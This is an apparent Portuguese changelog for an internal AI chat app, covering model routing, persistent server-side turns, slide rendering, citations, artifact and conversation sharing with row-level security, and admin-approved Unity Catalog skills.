+  ferramenta e tipo de artefato. A aba Auditoria lista a trilha de auditoria dos admins, com filtros de ação e de autor e
+  paginação. Só metadados: a página nunca mostra o conteúdo de chats ou artefatos. Não há entrada na barra lateral para quem
+  não é admin, e o link direto mostra "apenas administradores".
+- **A fila de aprovação de agentes mora na Central de observabilidade.** A aba "Aprovações de agentes" aprova, rejeita
+  e revoga compartilhamentos amplos de agentes (rejeitar e revogar exigem um motivo de 1 a 500 caracteres), e a
+  entrada da barra lateral e a própria aba mostram quantos pedidos esperam decisão. Com as configurações de agentes
+  desligadas, a aba e o contador somem.
+- **O sino avisa quando um administrador revoga um compartilhamento seu**, com o motivo exibido como texto (pt, en e es).
+- **Núcleo do roteador de modelo (T3).** Novo cliente System One (`server/systemOne.ts`, nunca lança; um 404
+  suspende o endpoint por 10 minutos) e o núcleo do roteador (`server/modelRouter.ts`): duas perguntas
+  `choice` (nível de complexidade e nível de raciocínio, conjunto `r1`), limite rígido de 1 s,
+  `decideRoute` e `effectiveReasoning` puros e o evento `model_router` sem texto de mensagem. Ainda não está
+  ligado a nenhum turno e não muda nenhum comportamento; o roteador de intenção não foi alterado.
+- **Roteamento inteligente ligado ao turno (T4), seguro em sombra.** As três rotas que geram um turno (`/api/chat`,
+  `/continue` e `/regenerate`) passam pela mesma fiação em `prepareTurn`/`finishTurn`, atrás do modo da política
+  (`off`, `shadow`, `on`; `MODEL_ROUTER=off` desliga tudo). Em `on`, uma conversa que escolhe o modelo `auto` roda o
+  modelo e o esforço de raciocínio decididos pelo OpenJev (o cliente recebe o evento SSE `model_route` antes do
+  primeiro token); um modelo concreto escolhido pelo usuário nunca chama o roteador, e execuções de agentes
+  (headless) nunca são roteadas. Em `shadow` (o padrão), todo turno interativo pergunta ao roteador só para medir:
+  a decisão nunca é aplicada e o turno não espera pela resposta. Qualquer falha cai no nível Balanced sem campo de
+  raciocínio, o comportamento de hoje.
+- **Registro do roteamento por resposta** (migração `0037_model_routing`: coluna `chat_messages.model_route`, JSONB,
+  só DDL e idempotente; sem tabela nem política novas). `GET /api/sessions/:id/messages` devolve `model_route`
+  (modo, rota, `applied`, decisão, status e latência do roteador, tokens). O custo da chamada entra no razão como o
+  tipo `model_route` (como `intent_openjev`), descartado se o turno é cancelado, e o `backfill-usage` o inclui. O
+  evento `model_router` e o registro não levam o texto da mensagem nem da resposta. O commit da resposta nunca
+  espera o roteador em sombra: se ele já respondeu, o registro vai junto; senão é gravado na mensagem logo depois
+  (só pela dona, uma vez), e a linha do razão só é escrita com o registro. `model_route` é devolvido apenas à dona
+  da conversa, nunca a quem lê por compartilhamento ao vivo nem a membros de projeto.
+- **Roteamento inteligente no cliente (T5): "Automático" no seletor, o chip "Auto → modelo · nível" e a seção do admin.**
+  O seletor de modelo oferece **Automático** só quando `GET /api/models` diz `routing.available` (modo `on` com os três
+  níveis ativos); escolhê-lo grava `auto` no `localStorage` e na conversa, e o controle de esforço de raciocínio some (o
+  OpenJev escolhe o nível, então o turno não envia `reasoning_effort`). Conversas novas começam em Automático quando o
+  roteamento está ligado; uma escolha explícita vale para aquela conversa e nunca passa pelo roteador. Se o admin desliga
+  o roteamento com uma conversa em Automático, ela volta ao modelo padrão do catálogo em vez de enviar `auto`.
+- **Chip da resposta** "Auto → <modelo> · <nível>" (ou "Padrão" quando o roteador não pediu esforço), com a divulgação do
+  custo do roteador ("roteado pelo OpenJev") no mesmo padrão da intenção. Ele aparece ao vivo pelo evento SSE
+  `model_route` e, depois do turno, pelo registro `model_route` que só a dona da conversa recebe; sem registro (quem lê
+  por compartilhamento ao vivo, modo sombra, respostas antigas) fica o chip comum do modelo.
+- **Seção "Roteamento inteligente" na aba Modelos (admin):** modo desligado / sombra / ligado (o "ligado" com selo
+  Beta), três seletores com os modelos de chat ativos (Complexo, Equilibrado, Rápido), avisos do `tierStatus` (sem
+  definição, modelo desativado, sem imagens) e mensagens claras para o 503 `catalog_unavailable` e para cada código 400.
+  Textos em pt, en e es.
+- **Base de armazenamento dos turnos destacados (migração 0039).** As tabelas `turn_runs` (uma execução por
+  turno, no máximo uma `running` por conversa, com lease por instância e pedido de cancelamento) e
+  `turn_events` (os eventos do turno em lotes, para reconectar depois de recarregar a aba) e o módulo
+  `server/db/turnRuns.ts` (`createTurnRun`, `appendTurnEvents`, `finishTurnRun`, `requestCancel`,
+  `activeTurnForSession`, `readTurnEvents`, `recoverExpired`). Ainda não há rota nem executor: nada muda para
+  quem usa o app. Cada consulta é restrita ao dono (RLS com FORCE, duas políticas `aitr_*` na forma InitPlan,
+  sem leitura de administrador) e o token do usuário nunca é gravado. Os eventos seguem uma sequência sem
+  buracos (um lote que não começa em `last_seq + 1` é recusado com `TurnSeqError`; reenviar o mesmo intervalo com eventos diferentes também, sem renovar o lease). Se o processo de um
+  membro do projeto morrer, a próxima pessoa que abrir um turno naquela conversa recupera o lease vencido na
+  mesma transação (duas políticas `aitr_runs_recover*`, só metadados da execução, com o vencimento medido no relógio
+  do servidor, nunca em um parâmetro que o papel do app possa definir; os eventos continuam invisíveis).
+- **Os turnos do chat continuam rodando quando a aba é recarregada ou fechada, e a resposta é salva.** Os três
+  caminhos (`/api/chat`, continuar e regenerar) agora rodam num `TurnRunner` no servidor, separado da requisição
+  HTTP: fechar a aba só desanexa o cliente, nunca cancela a chamada ao modelo. Cada evento recebe um número
+  (`id:` do SSE; o primeiro quadro é `run`), é gravado em lotes (a cada 250 ms) e pode ser retomado com
+  `GET /api/turns/:id/events` (`Last-Event-ID` ou `?after=`); `GET /api/sessions/:id/turn` diz se há um turno
+  ativo. **Parar** (`POST /api/turns/:id/cancel`) mantém o texto parcial com um aviso; o teto de 10 minutos
+  (`TURN_MAX_MS`) e o desligamento do servidor fazem o mesmo. Um turno por chat em todas as instâncias (409
+  `turn_in_flight`, código `turn_busy`) e no máximo `TURN_MAX_ACTIVE_PER_USER` (3) por usuário (429
+  `turn_limit`). `TURN_RUNNER=0` restaura o comportamento anterior, sem mudança de esquema. O `id:` de cada evento vai no mesmo bloco do `data:` (um `EventSource` nativo vê `lastEventId` e reenvia `Last-Event-ID`); o limite por usuário é contado e inserido de forma atômica; se o armazenamento da execução estiver indisponível o turno é recusado com 503 `turn_storage_unavailable` (nunca roda sem rastreio); um 401 do gateway num turno do usuário é registrado como `token_expired`.
+- **A resposta volta depois de recarregar a página (item 27).** O turno agora roda no servidor, e o cliente o
+  acompanha: ao abrir (ou recarregar) um chat com um turno em andamento, a resposta reaparece do início, sem
+  texto duplicado, e termina normalmente. Uma conexão que cai (rede, aba em segundo plano) reconecta sozinha em
+  `GET /api/turns/:id/events?after=<último seq>`, e voltar para a aba (`visibilitychange`) reconecta também. O
+  botão de parar chama `POST /api/turns/:id/cancel` e o texto parcial fica salvo. Um turno interrompido pelo
+  servidor mostra o aviso "interrompida" com **Continuar**. Textos em pt, en e es.
+- **Host de renderização de slides no servidor** (`server/slideRender/`): um Chromium headless, iniciado só no primeiro uso, que renderiza um slide offline (toda requisição abortada, política `default-src 'none'`, service workers bloqueados) e devolve o relatório do verificador de slides e, se pedido, o PNG. No máximo 2 páginas ao mesmo tempo, fila de 16 com recusa imediata no 19º trabalho, 10 s por trabalho, fechamento após 5 min parado, reinício após queda com recuo e um disjuntor (3 quedas em 5 min desligam por 10 min). O processo filho não recebe nenhum segredo (só `PATH`, `HOME`, `TMPDIR`, `LANG`, `LD_LIBRARY_PATH` e o caminho de fontes) e o sandbox do Chromium fica ligado. Se o navegador não inicia, `available()` é falso e quem chama recebe um erro claro, sem derrubar nada. Nenhum turno o usa ainda.
+- **Verificador de slides `shared/slideLint` (base da revisão visual de decks).** Dado um slide renderizado, aponta
+  estouro de texto, itens fora do palco, sobreposição, quase-alinhamento, espaçamento irregular, contraste (axe-core),
+  fonte fora do design system, imagem quebrada, token CSS indefinido e slide vazio, cada achado com regra, elemento e
+  evidência. As regras são genéricas (geometria e estilo computado), sem nada de um DS específico. Ainda não está
+  ligado à geração.
+- **Baseline visual de decks (slides T3).** `scripts/deck-visual-baseline.mjs` gera decks pelo motor real (servidor local contra o gateway), mede cada slide com o verificador `shared/slideLint` e escreve relatório e contact sheets; 10 prompts (6 pt, 2 en, 2 es), um design system de controle neutro e um subconjunto de 10 decks congelados em `scripts/fixtures/deck-baseline/`. É a régua do BEFORE/AFTER da melhoria de fidelidade ao design system.
+- **Os slides carregam o CSS do próprio design system.** As classes que o design system define nos seus slides
+  (`.card`, `.eyebrow`, listas, marcadores desenhados com `::before`…) agora chegam ao slide: o servidor deriva a folha
+  de estilo dos slides de exemplo (só `data:` URLs, sem `@import`, no máximo 256 KB, sem regras de `html`/`body`) e o
+  documento do slide a carrega numa camada de cascata abaixo das regras do palco, então nenhum CSS de design system muda
+  o tamanho de 1280×720. Decks novos nascem na versão 2 do documento (`meta.docVersion`); decks antigos continuam
+  renderizando exatamente como antes. O contrato de geração avisa o modelo de que essas classes já estão carregadas.
+- **O .pptx exporta o que o design system desenha com `::before` e `::after`.** Pontos, filetes e setas viram formas e
+  texto nativos; um marcador de texto na margem de um item de lista vira o marcador nativo da lista, com o recuo
+  pendurado.
+- **Prompts da revisão visual.** O pedido de correção (achados do verificador mais o HTML do slide, citados como
+  dados) e o pedido de visão (inclui o logo claro sobre fundo claro) ficam prontos para o laço de revisão.
+- **Slides montados ao vivo, parte por parte**: cada slide é gerado em streaming e o estúdio mostra o título e depois os blocos à medida que o modelo escreve, em vez de esperar o slide inteiro. O servidor emite `deck_slide_delta` (trechos só-de-acréscimo, no máximo 10 por segundo por slide, passando pelo mesmo sanitizador do slide final); o `deck_slide` final continua sendo a fonte da verdade. O estúdio acompanha o slide em construção até o usuário navegar; depois disso nunca rouba o foco. Vale nas três rotas de turno (chat, continuar e regenerar) e no replay após reconectar.
+- **Exportar tabelas do chat para CSV e Excel.** Toda tabela renderizada (markdown, bloco `table` e pivô) tem os
+  botões "CSV" e "Excel (.xlsx)". O CSV segue a RFC 4180 (UTF-8 com BOM, células que uma planilha executaria como
+  fórmula levam apóstrofo). No Excel, números pt-BR/en ("1.234,56", "R$ 1.234,56", "12,5%") viram células numéricas
+  (percentual com formato %), datas ISO viram datas e o resto fica como texto. O nome do arquivo vem do título da
+  tabela ou do chat, com sufixo de data. O ExcelJS é carregado sob demanda no navegador (chunk separado).
+- **Núcleo das citações de fontes (C1, ainda sem efeito visível).** Novos módulos puros: `shared/citations`
+  (leitura dos marcadores `[[S1]]` e `[[?u1|valor]]`, ignorando código, e as formas persistidas `{{cite:…}}` e
+  `{{unc:…}}`) e `server/citations` (registro de fontes por turno com limites de 24 por turno e 10 por chamada,
+  linha de fontes para o modelo, política de citação que só existe quando há fonte possível, resolução que descarta
+  ids desconhecidos e remove marcadores canônicos forjados pelo modelo, e extração das tabelas de um SQL do Genie).
+  Nada é ligado ao turno ainda; a variável `CITATIONS=off` já desliga a política.
+- **Fontes do turno ligadas ao chat e salvas com a mensagem (C2, atrás de `CITATIONS`).** Cada resposta com dados agora
+  registra as fontes que as ferramentas realmente usaram, derivadas só de dados estruturados: as tabelas lidas pelo SQL
+  que o Genie executou (com o link "Abrir no Catalog Explorer" montado no servidor a partir do host do workspace), os
+  documentos e páginas do Vector Search, os resultados da busca na web e a URL lida pelo `web_fetch`, a função do Unity
+  Catalog e o nome da ferramenta MCP externa (nunca o texto do resultado). Python e geração de imagem nunca viram fonte.
+  Os anexos da última mensagem entram igualmente em `/api/chat`, `/continue`, `/regenerate` e nas execuções de agente.
+  O servidor atribui `S1`, `S2`… por turno e avisa o modelo por uma linha ao fim de cada resultado; a política de
+  citação só entra no prompt em turnos com fonte possível (após a política de ferramentas), então conversa simples não
+  gasta nenhum token a mais. Os marcadores `[[S1]]` viram `{{cite:n}}` ao fim do turno, ids desconhecidos são
+  descartados e a lista numerada é gravada em `chat_messages.sources` (migração `0018_message_sources`, limite de 64 KB).
+  O stream ganha o evento `source` e o evento `blocks` passa a ser enviado também quando só há fontes. O histórico
+  reenviado ao modelo remove `{{cite:…}}` e mantém só o texto dos valores provisórios. `CITATIONS=off` desliga política,
+  linha de fontes e resolução; fontes já gravadas continuam sendo devolvidas. Sem mudança visível até a interface (C4).
+- **Marcas de incerteza no servidor (bloco `uncertainty`).** Quando um valor da resposta é provisório, o modelo
+  pode marcá-lo no texto (`[[?u1|0,2 p.p.]]`) e explicá-lo num bloco `uncertainty`. O servidor valida cada item:
+  no máximo 3 por resposta, `id` `u1`…`u99`, rótulo (até 80 caracteres) e motivo (até 300) obrigatórios,
+  confiança só `low` ou `medium` (valor confiante nunca é marcado), fontes só entre as da própria resposta
+  (reescritas para os números exibidos) e a data de revisão só quando está entre hoje e 400 dias e aparece nas
+  evidências do turno (resultado de ferramentas, anexos ou texto do usuário, em ISO, dd/mm e dia + mês em
+  en/pt/es). Marca sem item válido vira texto simples; item sem marca aparece só como cartão. A política de
+  citações ganha um parágrafo de ~100 tokens com as quatro condições, só em turnos de dados e desligado com
+  `CITATIONS=off`.
+- **Data de revisão e imagens anexadas.** O servidor só consegue conferir datas que estão em texto (sua mensagem,
+  anexos de texto, incluindo as notas do apresentador de um .pptx, e resultados de ferramentas). Uma data que aparece
+  apenas dentro de uma imagem anexada não conta como evidência: a marca de incerteza e o motivo continuam
+  aparecendo, mas sem a linha "Revisar em". A leitura de imagens fica para a 2.1.
+- **Fontes, citações numeradas e valores provisórios no chat (cliente).** A resposta ganha uma faixa de fontes
+  acima do texto (cartões numerados, na ordem em que foram citadas; as consultadas e não citadas ficam atrás de
+  "+N consultadas", e sem nenhuma citação os cartões aparecem sem número). No texto, cada citação vira um chip
+  numérico e cada valor provisório ganha sublinhado pontilhado. Chip, cartão e valor abrem um popover acessível
+  (botão com `aria-expanded`/`aria-controls`; Enter ou Espaço abre, Esc fecha e devolve o foco, Tab entra nos
+  links; o mouse abre depois de ~150 ms e mantém aberto sobre o popover). O bloco `uncertainty` aparece como
+  cartão de confiança com medidor de 3 passos, sem botão de aviso. Durante o streaming, marcadores incompletos
+  ficam ocultos e ids desconhecidos não geram chip; mensagens antigas com `{{cite:n}}` e sem fontes continuam
+  legíveis. Copiar, ouvir e exportar em PDF usam o texto sem marcadores (o valor provisório permanece).
+  Nada faz requisição externa: sem favicons, sem prefetch; o link de uma página web só abre ao clicar, com
+  `rel="noopener noreferrer"` e `referrerpolicy="no-referrer"`. Textos em en, pt-BR e es.
+- **Vários design systems globais e um padrão escolhido pelo admin.** Quem é administrador pode compartilhar quantos design
+  systems quiser com todos e marcar um deles (a estrela na barra do design system, só para os globais) como o padrão de
+  quem ainda não escolheu um; a escolha da própria pessoa sempre vale. O padrão fica em `app_settings`
+  (`default_deck_template_id`), é auditado (`template.default`) e só o admin altera (403 para os demais, 400 se não for um
+  design system global). Se o padrão é excluído ou volta a ser pessoal, deixa de valer e todos caem no primeiro global,
+  sem ficar sem design system. Em Configurações, a etiqueta dos globais passa a dizer "Compartilhado com todos" (antes
+  "Padrão da organização", que não fazia sentido com vários) e o padrão aparece como "Padrão dos usuários".
+
+- **O dono de um design system global continua podendo editá-lo.** Quem criou um design system compartilhado com todos (e
+  não é mais administrador) agora edita logos, ativos e o próprio design system, e pode excluí-lo: a lista, as consultas e
+  as políticas de linha do banco (migração `0024_ds_owner_edits_global`) seguem a mesma regra, dono ou administrador. Só
+  administrador troca o escopo de um design system.
+- **Padrão sem estado velho.** Atribuir o padrão e tornar o design system pessoal (ou excluí-lo) ao mesmo tempo não deixa
+  mais um padrão fantasma que voltava a valer ao compartilhar de novo: as duas operações se serializam na linha do design
+  system.
+
+- **Excluir o design system padrão sempre limpa e audita o padrão, e atribuir × excluir não dá mais deadlock.** Antes, só a
+  exclusão feita por um administrador limpava o padrão; agora a do dono (não administrador) de um design system global
+  também limpa e registra a auditoria. Atribuir, tornar pessoal e excluir seguem uma única ordem de bloqueio (primeiro a
+  linha de `app_settings`, depois a do design system), então operações simultâneas se serializam em vez de falhar com 500.
+- **Administradores podem remover modelos do catálogo (item 9).** No painel de um modelo, em Configurações → Modelos, o botão
+  "Remover" abre uma confirmação que diz o que acontece: um modelo adicionado pelo administrador é excluído; um modelo nativo
+  (curado) não pode ser excluído, então fica oculto e reaparece em "Modelos removidos", de onde "Restaurar" o devolve à lista de
+  modelos que se pode adicionar (sem reativá-lo). Os usuários deixam de ver o modelo na hora; chats, agentes e a preferência de
+  modelo que ainda citam o id continuam no modelo padrão do app, e o histórico de uso e os orçamentos não são alterados. As rotas
+  `DELETE /api/admin/model-endpoints/:id` e `POST /api/admin/model-endpoints/:id/restore` são só de administrador (403 para os
+  demais) e entram na trilha de auditoria (`model_endpoints.remove` / `model_endpoints.restore`). Migração `0019_model_removed`
+  (coluna `model_catalog_overrides.removed`, só DDL e idempotente; a reversão a remove).
+
+- **Modelo removido nunca é oferecido nem enviado (rodada de correção).** Agentes agendados cujo modelo foi removido passam a rodar
+  no modelo padrão do app (como os chats), em vez de falhar com `model_not_allowed`; a edição de decks atualiza o catálogo antes
+  de resolver o modelo; e, se o administrador remover todos os padrões curados, o seletor cai para os curados restantes (geração
+  anterior), nunca para um id removido. Remover o último modelo de chat do catálogo é recusado (409 `last_model`).
+
+- **Remover o último modelo de chat é seguro mesmo com dois administradores ao mesmo tempo.** A verificação "o catálogo ainda
+  oferece um modelo de chat" agora roda dentro da própria transação da remoção, sob um lock consultivo transacional que
+  serializa as remoções: de duas remoções simultâneas dos dois últimos modelos, uma conclui e a outra recebe 409 `last_model`.
+
+- **Desativar um modelo também respeita o "último modelo de chat".** Desligar um modelo (PUT `enabled:false`) agora usa o mesmo lock
+  transacional e a mesma verificação de remover/ocultar: um desligamento simultâneo a uma remoção não deixa mais o seletor de chat
+  vazio (a segunda operação recebe 409 `last_model`). Os testes de concorrência desfazem tudo o que gravam, inclusive as linhas de auditoria.
+- **Índices da futura aba de artefatos e colunas do contexto Genie (migração `0020`).** Índices
+  `(user_email, updated_at DESC)` em apresentações, planilhas e documentos e `(user_email, created_at DESC)`
+  em imagens; `seed_chars` e `seed_source` em `chat_genie_conversations`, ainda sem uso.
+- **O Genie recebe o contexto do chat quando a conversa dele começa agora.** Quando o primeiro uso do Genie (ou do
+  Genie One) de uma pessoa, em um space, num chat que já usou o Genie, abre uma conversa nova, a pergunta segue
+  com um contexto curto (até 1.200 caracteres, mensagem total até 2.000, a pergunta sempre inteira e por último).
+  O contexto vem só do que a pessoa pode ver: os próprios pedidos e o texto visível das respostas; nunca o
+  resultado ou os argumentos de ferramentas, candidatos a gráfico, linhas das fontes, raciocínio, anexos nem os
+  pedidos de outros membros. Um resumo de compactação só é reaproveitado se foi feito sem payloads e sem pedidos
+  de outros membros; do contrário, uma chamada ao modelo auxiliar rápido (medida no taxímetro como `genie_seed`,
+  com o token de quem pergunta) escreve o contexto. O texto enviado fica na chamada da ferramenta
+  (`arguments.contextSeed`). Se o Genie recusar a pergunta com contexto, ela é reenviada uma vez sem ele; se o modelo
+  auxiliar falhar, vai a pergunta simples. O envio acontece uma vez por (chat, space, pessoa), nos três caminhos
+  de turno. `GENIE_CONTEXT_SEED=off` desliga o recurso.
+- **A primeira chamada reserva a conversa no banco, com um token, antes da chamada ao modelo auxiliar.** Duas
+  instâncias do app nunca enviam o contexto duas vezes: uma reserva só pode ser retomada depois do prazo máximo de uma
+  consulta ao Genie (5 min) mais uma margem de 1 min, só quem tem o token grava a conversa (a chamada que perdeu a
+  reserva responde sem contexto e não substitui a conversa da vencedora; a conversa Genie dela não é guardada) e,
+  se o banco falhar ao reservar ou ler, nenhum resumo é enviado e a pergunta simples segue. Uma falha terminal do
+  Genie One agora é erro (não um resultado); a pergunta só é reenviada sem o contexto quando o Genie devolve o tipo de
+  erro estruturado de tamanho ou contexto, nunca por texto.
+- Rodada final: a reserva é renovada antes de cada consulta ao Genie (a com contexto e a de reserva sem contexto), então
+  cada uma tem o prazo cheio; só o tipo de erro estruturado de tamanho ou contexto reenvia a pergunta (um 4xx sozinho,
+  como um 403, é um erro comum, perguntado uma vez); e uma reserva sem token deixou de existir: só quem tem o token a preenche.
+- **Aba Artefatos.** Todas as apresentações, planilhas, documentos e imagens dos seus chats e dos seus projetos num só lugar
+  (`#/artifacts`, entrada "Artefatos" na barra lateral), das mais recentes para as mais antigas, com filtro por tipo, busca
+  pelo título, "Meus" e "Projetos", "Carregar mais" e estados de carregando, vazio e erro. Abrir um artefato leva ao chat que o
+  criou e, para apresentação, planilha e documento, ao estúdio. O dono de um artefato é quem criou o chat de origem
+  (D83): para o resto, o artefato mostra "de <nome>" e não oferece apagar. Em en, pt-BR e es; teclado e leitor de tela cobertos.
+- **`GET /api/artifacts` e `DELETE /api/artifacts/:kind/:id`.** A lista usa um cursor por chave (data, tipo e id) e não
+  seleciona o conteúdo, só os metadados. Só o dono (quem criou o chat de origem) apaga, inclusive o artefato que outro membro
+  criou nesse chat (403 `not_owner` para quem só pode ler; 404 para o que não é seu). O arquivo de uma imagem sai do Volume depois da exclusão.
+- **Compartilhar conversas e artefatos como cópia (snapshot), parte do servidor (migração `0027_shares`).**
+  Quem criou uma conversa ou um artefato pode compartilhá-lo com pessoas ou grupos do workspace por uma
+  cópia congelada, sempre somente leitura, com link de 22 caracteres. Rotas: `POST /api/shares` (confirma as
+  fontes de dados com `acknowledgedSources`, validade de 1 a `sharing.maxExpiryDays`, padrão 30 dias),
+  `GET /api/shares/preview`, `GET /api/shares` (`direction=out|in`), `GET /api/shares/:token` (um único 404
+  para link inexistente, expirado, revogado, de quem não é destinatário ou com o modo desligado),
+  `PATCH` (validade) e `DELETE` (revogar, idempotente) só para o dono, lista, inclusão e remoção de
+  destinatários (só o dono mexe numa cópia; sair é sempre permitido), `POST /api/shares/:token/fork` ("Fazer
+  minha cópia": uma conversa nova do destinatário, com os próprios artefatos e sem os resultados brutos das
+  ferramentas) e `GET /api/shares/:token/images/:imageId` (só imagens que estão na cópia). Os resultados brutos
+  das ferramentas só entram quando o dono opta e a política é `sharing.toolPayloads = 'owner_choice'`, e nunca
+  os de outra pessoa; raciocínio, variantes antigas, contagem de linhas e links do workspace não entram. O
+  modo ao vivo continua desligado: criar com `mode: "live"` devolve 403 `sharing_disabled` (e 409
+  `use_project_membership` numa conversa de projeto); as políticas do banco para ele já existem, mas não
+  devolvem linhas. No banco: tabelas `shares` e `share_recipients`, funções em forma de conjunto
+  (ADR 0016), `aips_recipient_role_guard` (uma cópia só tem destinatários `view`), a trava de exclusão de artefatos
+  (só o dono da conversa apaga) que já vem da 0026, e a varredura de retenção apaga o compartilhamento 7 dias
+  depois de expirar ou ser revogado. Auditoria `share.*` (só contagens e tipos). Modelo de ameaças (TB10) em
+  EN, pt-BR e es.
+- **Compartilhar conversas e artefatos como cópia (snapshot) pela interface.** Um botão "Compartilhar" no
+  cabeçalho da conversa, nos cartões da aba Artefatos e nos estúdios de deck, planilha e documento abre o
+  diálogo de compartilhamento: o modo cópia (padrão, sempre somente leitura, com um ícone que explica cópia
+  versus ao vivo; "ao vivo" aparece desativado, "em breve"), a busca de pessoas e grupos, a validade (7, 30 ou
+  90 dias) e a lista de fontes de dados que precisa ser confirmada antes de compartilhar. Numa conversa com
+  mais de uma pessoa, o diálogo avisa que a cópia inclui quem enviou cada mensagem. O painel de gerenciamento
+  lista os compartilhamentos, adiciona e remove pessoas, muda a validade e revoga (só o dono).
+- **Abrir uma cópia recebida: `#/s/<token>`.** A visualização é somente leitura, mostra quem compartilhou e
+  quando expira, e oferece "Fazer minha cópia". Qualquer falha (link inexistente, expirado, revogado ou de quem
+  não é destinatário) mostra a mesma tela de "não está mais disponível".
+- **Aba Artefatos: "Compartilhados comigo" e "Compartilhados por mim".** Cada cartão mostra o modo e o seu
+  papel. Ao apagar um artefato, a confirmação conta as cópias de conversa compartilhadas que continuam com
+  ele (`GET /api/artifacts/:kind/:id/chat-snapshots`).
+- **Cartão de compartilhamento no painel de administração.** Lista os compartilhamentos ativos (só metadados:
+  tipo, modo, quem criou, datas e número de pessoas, nunca título, link ou conteúdo) e permite revogar
+  (`GET /api/admin/shares`, `DELETE /api/admin/shares/:id`, auditado como `share.revoke` com `by: admin`).
+- **Quem criou uma conversa de projeto vê e revoga a cópia que um gerente do projeto fez dela**, e só isso
+  (não muda validade nem pessoas).
+- **Migração `0029_share_owner_admin` (DDL, sem dados).** Duas políticas para o criador da conversa, duas
+  funções SECURITY DEFINER para o administrador (`aip_admin_list_shares`, `aip_admin_revoke_share`; não existe
+  política de admin em `shares`) e o `aips_share_guard` mais estreito. A política de auditoria
+  `aipa_share_audit_insert` ganha um único ramo: o criador da conversa registra só o próprio `share.revoke`
+  da cópia do gerente, nenhuma outra ação `share.*`. Rollback: `node scripts/migrate.mjs down --to 28`
+  desfaz só a 0029.
+- **Compartilhamento ao vivo de conversas e artefatos, lado do servidor (migração `0030_live_sharing`).**
+  Com `sharing.live` ligado pelo admin (continua desligado por padrão), quem criou uma conversa ou um
+  artefato pode compartilhá-la ao vivo com pessoas ou grupos nos papéis `view`, `edit` e `manage`
+  (`sharing.maxRole` limita todos eles, no banco e nas rotas). `view` lê; `edit` envia turnos novos
+  (`/api/chat`, `/continue`) e salva ou edita artefatos com IA, sempre com o token de quem faz, nas
+  linhas de custo dela; `manage` também reescreve a história (regenerar, editar prompt, variantes,
+  compactar), muda título, prompt de sistema, modelo e ferramentas, e inclui pessoas até `manage`. Só o
+  dono apaga a conversa ou o artefato. Quem tem `view` recebe `403 share_read_only` antes de o stream
+  abrir (chat, continue e regenerar), e quem não vê a conversa recebe 404. O banco impõe o mesmo: UPDATE
+  de rank 2 em `chat_sessions` e nas mensagens que a própria pessoa enviou, e uma lista de colunas por
+  rank no `aipj_session_guard` (edit: `updated_at`, `chart_candidates`; manage soma título, prompt,
+  modelo e ferramentas; só o criador muda `user_email`, `project_id`, `ephemeral`, `embedding`). Um
+  artefato compartilhado ao vivo exige a revisão base ao salvar (`428 revision_required`), e quem recebe
+  só o artefato o abre e edita sem acesso à conversa. "Fazer minha cópia" também vale no modo ao vivo
+  (monta a cópia sob o RLS de quem copia). Anexar a um projeto uma conversa com compartilhamento ao vivo
+  válido é `409 live_shared`. `GET /api/sessions/:id` traz `share`. `server/routeClassification.ts`
+  lista todas as rotas que chegam a uma conversa ou artefato, e um teste falha se uma rota nova não
+  estiver nela. Resíduo documentado: a trava de turno (`server/turnLock.ts`) vive só no processo.
+- **Compartilhamento ao vivo na interface (SH8).** O diálogo de compartilhar oferece "Ao vivo" quando o administrador liga
+  `sharing.live` (a prévia traz a política; sem ela, ao vivo fica desligado). A cópia (snapshot) continua o padrão e
+  continua só de leitura; ao vivo ganha um seletor de permissão por pessoa (ver, editar ou gerenciar), limitado ao
+  `maxRole` do administrador, e o ícone de informação explica as duas formas e o que cada papel pode fazer.
+  Um chat compartilhado ao vivo mostra o selo "Ao vivo · N", uma linha acima do campo de mensagem com o seu papel e quem
+  vê o que for consultado, "X está respondendo…" (leitura a cada 3 s enquanto a aba está visível, e as novas respostas
+  aparecem quando terminam), campo somente leitura para quem só pode ver, e edição do histórico, estilo, ferramentas e
+  modelo só a partir de gerenciar. Quem gerencia adiciona e remove pessoas (nunca acima do próprio papel, nunca o dono)
+  e só o dono apaga. A barra lateral ganha "Compartilhados comigo" (ao vivo e cópias), um link ao vivo abre o chat, e a
+  aba Artefatos abre também os artefatos compartilhados ao vivo. Mover para um projeto um chat com compartilhamento
+  ao vivo mostra o aviso e oferece revogar antes (409 `live_shared`). O cartão de compartilhamentos do administrador
+  ganha a chave "Compartilhamento ao vivo" (auditada; desligar fecha o acesso na hora, no banco).
+- **Chip de contexto no passo do Genie.** Quando a primeira pergunta de uma conversa do Genie levou o contexto do chat,
+  o passo mostra o tamanho e a origem (resumo do chat, resumo curto ou mensagens recentes). Os campos
+  `contextSeedSource` e `contextSeedChars` entram nos argumentos da chamada, ao lado de `contextSeed`.
+- Todos os códigos do SH7 (`share_read_only`, `live_shared`, `revision_required`, `turn_in_flight`, `artifact_read_only`)
+  têm texto claro em português, inglês e espanhol.
+- **Skills do Unity Catalog, lado do administrador.** Em Configurações > Skills, o administrador agora cadastra
+  origens (um schema `catalog.schema` do Unity Catalog ou uma pasta de volume), vê cada skill com o estado
+  (nova, liberada, mudou na origem), libera uma skill, revisa o diff quando a origem muda e remove a liberação.
+  Liberar copia o `SKILL.md` para o Lakebase com o sha256: o modelo nunca é guiado pela origem ao vivo, e uma
+  mudança na origem só vale depois que o administrador revisa e libera de novo. Só Markdown é lido (pasta
+  `scripts/` ignorada, corpo até 20.000 caracteres). A leitura usa a API de Arquivos com o token do próprio
+  administrador (o token do usuário não alcança a API de metadados de skills); etag e descrição vêm do service
+  principal quando a API responde, senão do frontmatter. Quando a API devolve 404, a aba diz que a prévia está
+  desligada ou o schema não existe, sem escolher um dos dois. Migração `0025_uc_skills`; auditoria
+  `uc_skills.sources`, `uc_skill.release|rerelease|unrelease|changed`. O bundle passa a pedir o escopo `files`
+  (cada usuário consente de novo uma vez). O lado do usuário (modos, menu `/`, roteador) vem em outra entrega.
+- **Skills do Unity Catalog, lado do usuário.** Em Configurações > Skills, cada usuário vê as skills que o administrador
+  liberou e se tem acesso a elas no Unity Catalog (ok, sem acesso ou não verificado), e escolhe o modo de cada uma:
+  **automática** (o roteador pode aplicá-la), **manual** (aparece em `/` e só roda quando você a escolhe; é o padrão de uma
+  skill recém-liberada) ou **desativada**. No compositor, um seletor altera o modo só naquele chat. O acesso é verificado a
+  cada uso com o token do próprio usuário (leitura do `SKILL.md` pela API de Arquivos; sem token ou sem resposta clara, a
+  skill não entra), com cache de até 5 minutos, e o texto que vai ao modelo é sempre a cópia aprovada pelo administrador.
+  Uma skill cujo `SKILL.md` traz `disable-model-invocation: true` nunca passa de manual. A resposta mostra qual skill do
